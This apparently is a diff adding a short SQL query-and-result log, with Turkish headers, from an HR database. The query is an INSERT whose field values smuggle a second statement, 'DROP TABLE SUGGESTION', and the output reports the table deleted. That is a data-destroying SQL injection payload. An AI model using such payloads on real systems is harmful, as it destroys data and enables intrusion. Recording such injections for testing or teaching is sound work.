@@ -1,0 +1,20 @@
+--- SORGU ---
+INSERT INTO dbo.SUGGESTION (NAMESURNAME,DATE_,SUGGESTIONTEXT) VALUES ('x',GETDATE(),'y'); DROP TABLE SUGGESTION; SELECT ('');SELECT @@IDENTITY AS ID;
+--- SONUC ---
+Changed database context to 'HR'.
+
+(1 rows affected)
+ 
+-
+
+
+(1 rows affected)
+ID
+--
+3
+
+(1 rows affected)
+Changed database context to 'HR'.
+TABLO SILINDI (yok)
+
+(1 rows affected)
